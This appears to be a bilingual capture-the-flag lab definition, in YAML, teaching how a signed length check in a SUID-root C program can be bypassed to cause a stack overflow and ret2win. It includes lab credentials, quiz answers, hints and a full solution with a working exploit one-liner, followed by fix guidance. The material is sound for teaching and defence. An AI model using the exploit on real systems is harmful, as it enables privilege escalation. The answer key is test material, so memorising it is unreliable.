@@ -1,0 +1,319 @@
+id: bin04-intoverflow
+path: binary
+area: binary
+level: medio
+score: 6
+order: 4
+tags: [binary-exploitation, integer-overflow, buffer-overflow, pwn]
+guides: [linux-base, report, metodo]
+cwes: [190, 121]
+title: {it: "BIN04 · Integer overflow: aggirare un controllo di dimensione e arrivare a win()", en: "BIN04 · Integer overflow: bypass a size check and reach win()"}
+summary:
+  it: "Un programma C legge una lunghezza e poi quei byte in un buffer di stack, con un controllo di dimensione che sembra sicuro. Ma la lunghezza e' un intero CON SEGNO e la dimensione di read() e' SENZA segno: una lunghezza negativa passa il controllo e diventa enorme, provocando uno stack overflow che dirotti su win() (SUID root). Poi impari a correggere il difetto."
+  en: "A C program reads a length and then that many bytes into a stack buffer, behind a size check that looks safe. But the length is a SIGNED integer while read()'s size is UNSIGNED: a negative length passes the check and becomes huge, causing a stack overflow you redirect to win() (SUID root). Then you learn how to fix the flaw."
+lesson:
+  it: |
+    ## Interi con segno e senza segno
+    In C un `int`/`short` e' **con segno**: puo' valere anche numeri **negativi**. Le funzioni che
+    lavorano con dimensioni di memoria usano invece `size_t`, un tipo **senza segno** (mai negativo). Il
+    terzo argomento di `read(fd, buf, count)` e' proprio un `size_t`.
+
+    Quando un valore **con segno negativo** viene convertito in un tipo **senza segno**, non diventa zero:
+    i suoi bit vengono reinterpretati come un numero **grande**. A 16 bit, `-1` (bit `0xFFFF`) diventa
+    `65535`; a 64 bit diventa un numero enorme. Questo e' il cuore di molte vulnerabilita' **CWE-190
+    *Integer Overflow or Wraparound*** (qui nella forma del *signedness error*).
+
+    ## Il difetto: un controllo di dimensione con segno
+    Un programma vuole leggere `n` byte in un `char buf[64]` e, per sicurezza, controlla la lunghezza:
+
+    ```
+    short n; read(0, &n, sizeof(n));   // n e' CON SEGNO
+    if (n <= 64) {                     // "accetto solo cio' che sta in buf"
+        read(0, buf, (unsigned short)n);
+    }
+    ```
+
+    Sembra prudente, ma ha due facce incoerenti dello stesso valore:
+    - nel **controllo** `n <= 64`, `n` e' letto come **con segno**: un `n` **negativo** (es. `-1`) rende la
+      condizione **vera** (`-1 <= 64`) e **passa**;
+    - nella **read**, lo stesso `n` e' usato come dimensione **senza segno**: `-1` non e' piccolo, vale
+      `65535`. `read()` puo' quindi scrivere **molto oltre** i 64 byte di `buf`.
+
+    Il controllo verifica solo il **limite superiore** e **non rifiuta i valori negativi**: e' aggirabile.
+
+    ## Dall'overflow al dirottamento (ret2win)
+    Superato il controllo, l'input traborda da `buf` e sovrascrive il **RBP salvato** e poi
+    l'**indirizzo di ritorno** della funzione (CWE-121 *Stack-based Buffer Overflow*). Come in BIN01, nel
+    binario esiste gia' una funzione **`win()`** mai chiamata: basta mettere il suo indirizzo
+    sull'indirizzo di ritorno (**ret2win**) e l'esecuzione salta li'. `win()`, SUID root, stampa la flag.
+
+    Nota: `read()` copia **solo i byte disponibili** sullo stdin (il tuo payload), non 65535: e' il
+    controllo aggirato a **permettere** la scrittura oltre `buf`, non la quantita' esatta richiesta.
+
+    Per essere **deterministico** il binario e' compilato senza due protezioni:
+    - **niente stack canary** (`-fno-stack-protector`): l'overflow dell'indirizzo di ritorno non viene
+      rilevato;
+    - **niente PIE** (`-no-pie`): gli indirizzi sono **fissi**, quindi `win()` si legge una volta con
+      `nm`/`objdump`.
+
+    L'obiettivo della lezione e' capire **perche'** un confronto con segno usato come dimensione senza
+    segno rompe un controllo, e come si **corregge** (tipi senza segno per le dimensioni, controllo di
+    **entrambi** i limiti, rifiuto dei negativi, letture limitate, canary e FORTIFY).
+  en: |
+    ## Signed vs unsigned integers
+    In C an `int`/`short` is **signed**: it can also hold **negative** numbers. Functions that deal with
+    memory sizes use `size_t` instead, an **unsigned** type (never negative). The third argument of
+    `read(fd, buf, count)` is exactly a `size_t`.
+
+    When a **negative signed** value is converted to an **unsigned** type it does not become zero: its bits
+    are reinterpreted as a **large** number. At 16 bits, `-1` (bits `0xFFFF`) becomes `65535`; at 64 bits it
+    becomes a huge number. This is the heart of many **CWE-190 *Integer Overflow or Wraparound***
+    vulnerabilities (here as a *signedness error*).
+
+    ## The flaw: a signed size check
+    A program wants to read `n` bytes into a `char buf[64]` and, to be safe, checks the length:
+
+    ```
+    short n; read(0, &n, sizeof(n));   // n is SIGNED
+    if (n <= 64) {                     // "only accept what fits in buf"
+        read(0, buf, (unsigned short)n);
+    }
+    ```
+
+    It looks careful, but it uses two inconsistent faces of the same value:
+    - in the **check** `n <= 64`, `n` is read as **signed**: a **negative** `n` (e.g. `-1`) makes the
+      condition **true** (`-1 <= 64`) and **passes**;
+    - in the **read**, the same `n` is used as an **unsigned** size: `-1` is not small, it is `65535`.
+      `read()` can therefore write **far past** the 64 bytes of `buf`.
+
+    The check only validates the **upper** bound and **does not reject negative values**: it is bypassable.
+
+    ## From overflow to hijack (ret2win)
+    Once the check is bypassed, the input spills out of `buf` and overwrites the **saved RBP** and then the
+    function's **return address** (CWE-121 *Stack-based Buffer Overflow*). As in BIN01, the binary already
+    contains a **`win()`** function that is never called: put its address over the return address
+    (**ret2win**) and execution jumps there. `win()`, being SUID root, prints the flag.
+
+    Note: `read()` copies **only the bytes available** on stdin (your payload), not 65535: it is the
+    bypassed check that **allows** writing past `buf` at all, not the exact requested count.
+
+    To be **deterministic** the binary is compiled without two protections:
+    - **no stack canary** (`-fno-stack-protector`): overwriting the return address is not detected;
+    - **no PIE** (`-no-pie`): addresses are **fixed**, so you read `win()` once with `nm`/`objdump`.
+
+    The goal of the lesson is to understand **why** a signed comparison used as an unsigned size breaks a
+    check, and how to **fix** it (unsigned types for sizes, check **both** bounds, reject negatives, bounded
+    reads, canary and FORTIFY).
+briefing:
+  it: |
+    Hai un accesso SSH di basso livello sul nodo laboratorio della *Ditta Morandi*, **10.66.83.10**,
+    con le credenziali **utente / utente**.
+
+    Sul sistema c'e' un programma didattico SUID root: **`/usr/local/bin/vuln`** (sorgenti in
+    `/usr/local/src/vuln.c`). Chiede una **lunghezza**, applica un **controllo di dimensione** e poi
+    legge quei byte in un buffer. Contiene una funzione `win()` mai richiamata sul percorso normale.
+
+    Obiettivi:
+    1. leggi la flag dell'utente (`/home/utente/user.txt`);
+    2. nota che il controllo di dimensione usa un intero **con segno**: invia una **lunghezza negativa**
+       per aggirarlo, provoca uno **stack overflow** e **dirotta l'esecuzione su `win()`**: girando come
+       root, stampera' la flag finale;
+    3. leggi la flag di root e annota **la causa del difetto**, **perche' il controllo fallisce** e
+       **quale corruzione di memoria** ne deriva.
+  en: |
+    You have a low-level SSH access on *Ditta Morandi*'s lab node, **10.66.83.10**, with the credentials
+    **utente / utente**.
+
+    On the system there is a SUID-root training program: **`/usr/local/bin/vuln`** (source in
+    `/usr/local/src/vuln.c`). It asks for a **length**, applies a **size check** and then reads that many
+    bytes into a buffer. It contains a `win()` function that is never called on a normal path.
+
+    Goals:
+    1. read the user flag (`/home/utente/user.txt`);
+    2. notice that the size check uses a **signed** integer: send a **negative length** to bypass it,
+       trigger a **stack overflow** and **redirect execution to `win()`**: running as root, it will print
+       the final flag;
+    3. read the root flag and note **the root cause of the flaw**, **why the check fails** and **which
+       memory corruption** it enables.
+networks:
+  - {name: lan, subnet: 10.66.83.0/24, attacker: true}
+hosts:
+  - {name: box, build: box, hostname: box, ips: {lan: 10.66.83.10}, mem_mb: 64, cpus: 0.5}
+flags:
+  - {id: user, title: {it: "Accesso iniziale", en: "Initial access"}, points: 10, host: box, path: /home/utente/user.txt, owner: "utente:utente", mode: "0600"}
+  - {id: root, title: {it: "Root via integer overflow -> ret2win", en: "Root via integer overflow -> ret2win"}, points: 40, host: box, path: /root/root.txt, owner: "root:root", mode: "0600"}
+questions:
+  - {id: causa, points: 5, prompt: {it: "Qual e' la causa alla radice del difetto (il tipo di bug sulla lunghezza)?", en: "What is the root cause of the flaw (the bug type on the length)?"}, answers: ["integer overflow", "signedness", "signed integer", "int overflow", "re:(?i)integer.?overflow|signed|signedness|int.?overflow"]}
+  - {id: controllo, points: 5, prompt: {it: "Perche' il controllo 'n <= 64' non ferma l'attacco?", en: "Why does the 'n <= 64' check fail to stop the attack?"}, answers: ["negative passes", "size_t unsigned", "unsigned cast", "it wraps", "re:(?i)negative|size_t|unsigned|cast|wraps"]}
+  - {id: corruzione, points: 5, prompt: {it: "Quale corruzione di memoria viene abilitata dal controllo aggirato?", en: "Which memory corruption does the bypassed check enable?"}, answers: ["stack overflow", "stack buffer overflow", "buffer overflow", "overflow", "re:(?i)stack.?overflow|buffer.?overflow|overflow"]}
+hints:
+  - {cost: 2, text: {it: "Leggi `/usr/local/src/vuln.c`: la lunghezza `n` e' un intero **con segno** e il controllo e' `if (n <= 64)`. Il controllo verifica solo il limite superiore: non rifiuta i numeri negativi.", en: "Read `/usr/local/src/vuln.c`: the length `n` is a **signed** integer and the check is `if (n <= 64)`. The check only validates the upper bound: it does not reject negative numbers."}}
+  - {cost: 4, text: {it: "Una lunghezza **negativa** (es. `-1`) passa `n <= 64`, ma `read()` usa la dimensione come `size_t` (senza segno): `-1` diventa un valore grande (65535) e `read()` scrive oltre `buf[64]` -> stack overflow. L'input si manda come **2 byte grezzi little-endian**: `-1` = `\\xff\\xff`.", en: "A **negative** length (e.g. `-1`) passes `n <= 64`, but `read()` uses the size as a `size_t` (unsigned): `-1` becomes a large value (65535) and `read()` writes past `buf[64]` -> stack overflow. The input is sent as **2 raw little-endian bytes**: `-1` = `\\xff\\xff`."}}
+  - {cost: 6, text: {it: "Dopo i 2 byte di lunghezza, manda l'overflow: offset = `buf[64]` + 8 (RBP salvato) = **72** byte, poi l'indirizzo di `win()` (little-endian, 8 byte). `WIN=$(nm /usr/local/bin/vuln | awk '$3==\"win\"{print $1}')`; `python3 -c \"import sys,struct; sys.stdout.buffer.write(struct.pack('<h',-1)+b'A'*72+struct.pack('<Q',int('$WIN',16)))\" | /usr/local/bin/vuln`. Conferma l'offset con `objdump -d` (cerca `sub $0x50,%rsp` e `buf` a `-0x40(%rbp)` -> 0x40+8 = 72).", en: "After the 2 length bytes, send the overflow: offset = `buf[64]` + 8 (saved RBP) = **72** bytes, then `win()`'s address (little-endian, 8 bytes). `WIN=$(nm /usr/local/bin/vuln | awk '$3==\"win\"{print $1}')`; `python3 -c \"import sys,struct; sys.stdout.buffer.write(struct.pack('<h',-1)+b'A'*72+struct.pack('<Q',int('$WIN',16)))\" | /usr/local/bin/vuln`. Confirm the offset with `objdump -d` (look for `sub $0x50,%rsp` and `buf` at `-0x40(%rbp)` -> 0x40+8 = 72)."}}
+solution:
+  it: |
+    ## 1. Accesso iniziale
+    Dal terminale attaccante:
+    ```
+    ssh utente@10.66.83.10          # password: utente
+    cat ~/user.txt                  # flag utente (leggibile direttamente)
+    cat ~/LEGGIMI.txt               # accenna a /usr/local/bin/vuln e ai sorgenti
+    id                              # utente normale: niente sudo, niente gruppi speciali
+    ```
+
+    ## 2. Ricognizione del binario e del difetto
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> bit SUID (la 's'), proprietario root: girera' come root
+    file /usr/local/bin/vuln
+    # ELF 64-bit ... no PIE ("executable", non "PIE/shared object") -> indirizzi FISSI
+    ```
+    Leggi i sorgenti (`cat /usr/local/src/vuln.c`). Il cuore e':
+    ```
+    short n; read(0, &n, sizeof(n));        // lunghezza: intero CON SEGNO (2 byte LE)
+    if (n <= 64) {                          // controllo CON SEGNO
+        read(0, buf, (unsigned short)n);    // dimensione SENZA segno -> n negativo = 65535
+    }
+    ```
+    `buf` e' `char buf[64]`. Il controllo verifica solo il limite **superiore** e usa `n` **con segno**:
+    un `n` **negativo** supera `n <= 64` ma, come `size_t` in `read()`, non e' piccolo.
+
+    ## 3. Aggirare il controllo con una lunghezza negativa
+    La lunghezza si invia come **2 byte grezzi little-endian** (il programma fa `read(0, &n, 2)`). Per
+    `n = -1` sono i byte `\xff\xff`. Un semplice test lo mostra andare in overflow (Segmentation fault):
+    ```
+    python3 -c "import sys,struct; sys.stdout.buffer.write(struct.pack('<h',-1)+b'A'*200)" | /usr/local/bin/vuln
+    # Segmentation fault -> il controllo e' stato aggirato e lo stack e' corrotto
+    ```
+    Con una lunghezza **piccola e positiva** (es. `10`) e un input corto NON c'e' overflow; con `n > 64`
+    il controllo rifiuta la lettura. Solo il valore **negativo** rompe il controllo.
+
+    ## 4. Trovare l'offset (buffer + RBP salvato)
+    L'indirizzo di ritorno sta subito dopo il buffer e il RBP salvato:
+    ```
+    objdump -d /usr/local/bin/vuln | sed -n '/<vuln>:/,/ret/p'
+    #   push   %rbp
+    #   mov    %rsp,%rbp
+    #   sub    $0x50,%rsp          <- frame
+    #   ...
+    #   lea    -0x40(%rbp),%rax    <- buf sta a rbp-64 (0x40)
+    ```
+    Quindi: 64 (buffer) + 8 (RBP salvato) = **72 byte** prima dell'indirizzo di ritorno.
+
+    ## 5. Trovare l'indirizzo di win()
+    Il binario e' `-no-pie`, l'indirizzo e' fisso:
+    ```
+    nm /usr/local/bin/vuln | grep -w win
+    # 0000000000401186 T win        (esempio: usa SEMPRE il valore del TUO binario)
+    ```
+
+    ## 6. Costruire il payload e prendere root
+    Lunghezza negativa (2 byte) + 72 byte di riempimento + l'indirizzo di win() little-endian (8 byte):
+    ```
+    WIN=$(nm /usr/local/bin/vuln | awk '$3=="win"{print $1}')
+    python3 -c "import sys,struct; sys.stdout.buffer.write(struct.pack('<h',-1)+b'A'*72+struct.pack('<Q',int('$WIN',16)))" \
+      | /usr/local/bin/vuln
+    # == programma didattico: integer overflow -> stack overflow (ret2win) ==
+    # ...
+    # <-- la flag di /root/root.txt stampata da win(), che gira come root
+    ```
+    `vuln` ritorna sull'indirizzo che hai messo (win); `win()`, con euid=root grazie al bit SUID, apre
+    `/root/root.txt` con `open/read/write` (niente shell, niente problema dash) e la stampa.
+
+    ## Perche' succede e come si corregge (il punto della lezione)
+    - **Dimensioni sempre senza segno**: una lunghezza/dimensione va tenuta in `size_t` (o `unsigned`),
+      mai in un `int`/`short` con segno usato poi come dimensione. Fonte unica e coerente del valore.
+    - **Controlla ENTRAMBI i limiti e rifiuta i negativi**: non basta `n <= 64`; serve
+      `if (n < 0 || n > (int)sizeof(buf)) rifiuta;` (oppure, con `size_t`, `if (n > sizeof(buf)) rifiuta;`).
+      Il difetto qui e' che il controllo guardava solo il tetto, non il pavimento.
+    - **Letture limitate alla dimensione del buffer**: `read(0, buf, sizeof(buf))`, `fgets(buf, sizeof(buf),
+      stdin)` o `scanf("%63s")`: la dimensione del buffer e' sempre il tetto reale.
+    - **Difesa in profondita'**: compila con `-fstack-protector-strong` (canary: un ritorno sovrascritto
+      aborta), `-D_FORTIFY_SOURCE=2 -O2` (controlli sulle funzioni rischiose), `-fPIE -pie` + ASLR
+      (`/proc/sys/kernel/randomize_va_space = 2`, indirizzi non fissi) e lascia **NX** attivo. In sintesi:
+      `gcc -O2 -fstack-protector-strong -fPIE -pie -D_FORTIFY_SOURCE=2 -o vuln vuln.c`.
+    - **Mai il bit SUID** su strumenti simili: `chmod u-s /usr/local/bin/vuln`. Un programma che tocca file
+      di root deve girare come servizio dedicato a privilegi minimi, non SUID root.
+  en: |
+    ## 1. Initial access
+    From the attacker terminal:
+    ```
+    ssh utente@10.66.83.10          # password: utente
+    cat ~/user.txt                  # user flag (directly readable)
+    cat ~/LEGGIMI.txt               # mentions /usr/local/bin/vuln and the source
+    id                              # a normal user: no sudo, no special groups
+    ```
+
+    ## 2. Binary and flaw recon
+    ```
+    ls -l /usr/local/bin/vuln
+    # -rwsr-xr-x 1 root root ...   -> SUID bit (the 's'), owner root: it runs as root
+    file /usr/local/bin/vuln
+    # ELF 64-bit ... no PIE (an "executable", not "PIE/shared object") -> FIXED addresses
+    ```
+    Read the source (`cat /usr/local/src/vuln.c`). The core is:
+    ```
+    short n; read(0, &n, sizeof(n));        // length: SIGNED integer (2 bytes LE)
+    if (n <= 64) {                          // SIGNED check
+        read(0, buf, (unsigned short)n);    // UNSIGNED size -> negative n = 65535
+    }
+    ```
+    `buf` is `char buf[64]`. The check only validates the **upper** bound and uses `n` as **signed**: a
+    **negative** `n` passes `n <= 64` but, as a `size_t` in `read()`, it is not small.
+
+    ## 3. Bypass the check with a negative length
+    The length is sent as **2 raw little-endian bytes** (the program does `read(0, &n, 2)`). For `n = -1`
+    those are the bytes `\xff\xff`. A quick test shows it overflow (Segmentation fault):
+    ```
+    python3 -c "import sys,struct; sys.stdout.buffer.write(struct.pack('<h',-1)+b'A'*200)" | /usr/local/bin/vuln
+    # Segmentation fault -> the check was bypassed and the stack is corrupted
+    ```
+    With a **small positive** length (e.g. `10`) and a short input there is NO overflow; with `n > 64` the
+    check rejects the read. Only the **negative** value breaks the check.
+
+    ## 4. Find the offset (buffer + saved RBP)
+    The return address sits right after the buffer and the saved RBP:
+    ```
+    objdump -d /usr/local/bin/vuln | sed -n '/<vuln>:/,/ret/p'
+    #   push   %rbp
+    #   mov    %rsp,%rbp
+    #   sub    $0x50,%rsp          <- frame
+    #   ...
+    #   lea    -0x40(%rbp),%rax    <- buf is at rbp-64 (0x40)
+    ```
+    So: 64 (buffer) + 8 (saved RBP) = **72 bytes** before the return address.
+
+    ## 5. Find win()'s address
+    The binary is `-no-pie`, the address is fixed:
+    ```
+    nm /usr/local/bin/vuln | grep -w win
+    # 0000000000401186 T win        (example: ALWAYS use the value from YOUR binary)
+    ```
+
+    ## 6. Build the payload and take root
+    Negative length (2 bytes) + 72 filler bytes + win()'s address little-endian (8 bytes):
+    ```
+    WIN=$(nm /usr/local/bin/vuln | awk '$3=="win"{print $1}')
+    python3 -c "import sys,struct; sys.stdout.buffer.write(struct.pack('<h',-1)+b'A'*72+struct.pack('<Q',int('$WIN',16)))" \
+      | /usr/local/bin/vuln
+    # == programma didattico: integer overflow -> stack overflow (ret2win) ==
+    # ...
+    # <-- the /root/root.txt flag, printed by win() running as root
+    ```
+    `vuln` returns into the address you placed (win); `win()`, with euid=root thanks to the SUID bit,
+    opens `/root/root.txt` with `open/read/write` (no shell, no dash problem) and prints it.
+
+    ## Why it happens and how to fix it (the point of the lesson)
+    - **Sizes are always unsigned**: a length/size belongs in a `size_t` (or `unsigned`), never in a signed
+      `int`/`short` later used as a size. One consistent source for the value.
+    - **Check BOTH bounds and reject negatives**: `n <= 64` is not enough; you need
+      `if (n < 0 || n > (int)sizeof(buf)) reject;` (or, with `size_t`, `if (n > sizeof(buf)) reject;`). The
+      flaw here is that the check looked only at the ceiling, not the floor.
+    - **Reads bounded by the buffer size**: `read(0, buf, sizeof(buf))`, `fgets(buf, sizeof(buf), stdin)` or
+      `scanf("%63s")`: the buffer size is always the real ceiling.
+    - **Defense in depth**: compile with `-fstack-protector-strong` (canary: an overwritten return aborts),
+      `-D_FORTIFY_SOURCE=2 -O2` (checks on risky functions), `-fPIE -pie` + ASLR
+      (`/proc/sys/kernel/randomize_va_space = 2`, non-fixed addresses) and keep **NX** on. In short:
+      `gcc -O2 -fstack-protector-strong -fPIE -pie -D_FORTIFY_SOURCE=2 -o vuln vuln.c`.
+    - **Never the SUID bit** on tools like this: `chmod u-s /usr/local/bin/vuln`. A program that touches
+      root's files should run as a dedicated least-privilege service, not SUID root.
